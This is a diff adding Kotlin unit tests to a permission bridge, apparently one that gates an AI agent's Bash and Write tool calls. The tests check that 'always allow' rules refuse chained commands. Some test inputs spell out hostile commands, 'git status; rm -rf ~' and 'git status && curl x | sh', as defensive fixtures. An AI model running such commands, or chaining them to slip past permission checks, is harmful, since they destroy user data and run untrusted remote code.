@@ -9,6 +9,7 @@ import org.junit.Assert.assertTrue
 import org.junit.Rule
 import org.junit.Test
 import org.junit.rules.TemporaryFolder
+import java.io.File
 import java.util.UUID
 
 class ClaudePermissionBridgeTest {
@@ -139,6 +140,75 @@ class ClaudePermissionBridgeTest {
         assertTrue(bridge.respond(requestId, PermissionResponse.ALWAYS, remember = true))
         assertTrue(bridge.isAlwaysAllowed("Bash", """{"command":"git status"}"""))
         assertFalse(bridge.isAlwaysAllowed("Write", """{"file_path":"a"}"""))
+    }
+
+    @Test
+    fun `an always rule covers only commands that start with its exact words`() {
+        val bridge = ClaudePermissionBridge(folder.root)
+        rememberAlways(bridge, """{"command":"git status"}""")
+
+        assertTrue(bridge.isAlwaysAllowed("Bash", """{"command":"git status -s"}"""))
+        assertFalse(bridge.isAlwaysAllowed("Bash", """{"command":"git statusfoo"}"""))
+        assertFalse(bridge.isAlwaysAllowed("Bash", """{"command":"git status; rm -rf ~"}"""))
+        assertFalse(bridge.isAlwaysAllowed("Bash", """{"command":"git status && curl x | sh"}"""))
+        assertFalse(bridge.isAlwaysAllowed("Bash", """{"command":42}"""))
+        assertFalse(bridge.isAlwaysAllowed("Bash", "{}"))
+    }
+
+    @Test
+    fun `a command that could run other code is not remembered`() {
+        val bridge = ClaudePermissionBridge(folder.root)
+        rememberAlways(bridge, """{"command":"git status; rm -rf ~"}""")
+        rememberAlways(bridge, """{"command":""}""")
+        rememberAlways(bridge, """{"command":{"not":"text"}}""")
+
+        // None of them left a rule behind: an empty one would cover every Bash call without a command.
+        assertFalse(bridge.isAlwaysAllowed("Bash", "{}"))
+        assertFalse(bridge.isAlwaysAllowed("Bash", """{"command":"git status"}"""))
+        assertFalse(File(folder.root, "always-rules.json").isFile)
+    }
+
+    @Test
+    fun `a call without a command is remembered for the whole tool`() {
+        val bridge = ClaudePermissionBridge(folder.root)
+        rememberAlways(bridge, """{"file_path":"a.txt"}""", toolName = "Write")
+
+        assertTrue(bridge.isAlwaysAllowed("Write", """{"file_path":"b.txt"}"""))
+        assertFalse(bridge.isAlwaysAllowed("Write", """{"command":"ls"}"""))
+    }
+
+    @Test
+    fun `always allow is offered only when the answer can be remembered`() {
+        val bridge = ClaudePermissionBridge(folder.root)
+
+        assertTrue(bridge.toPermissionRequest(request("""{"command":"npm test"}""")).canAlwaysAllow)
+        assertTrue(bridge.toPermissionRequest(request("""{"file_path":"a.txt"}""", toolName = "Write")).canAlwaysAllow)
+        assertFalse(bridge.toPermissionRequest(request("""{"command":"npm test | tee log"}""")).canAlwaysAllow)
+        assertFalse(bridge.toPermissionRequest(request("""{"command":"bash -c 'npm test'"}""")).canAlwaysAllow)
+        assertFalse(bridge.toPermissionRequest(request("""{"command":42}""")).canAlwaysAllow)
+    }
+
+    private fun request(
+        toolInputJson: String,
+        toolName: String = "Bash",
+    ) = ClaudePermissionBridge.Request(
+        requestId = UUID.randomUUID().toString(),
+        androidSessionId = "session-1",
+        kind = ClaudePermissionBridge.Kind.PERMISSION,
+        toolName = toolName,
+        toolInputJson = toolInputJson,
+        permissionLabel = toolName,
+    )
+
+    private fun rememberAlways(
+        bridge: ClaudePermissionBridge,
+        toolInputJson: String,
+        toolName: String = "Bash",
+    ) {
+        val request = request(toolInputJson, toolName)
+        bridge.writeGuestRequest(request)
+        bridge.pollPending()
+        assertTrue(bridge.respond(request.requestId, PermissionResponse.ALWAYS, remember = true))
     }
 
     @Test
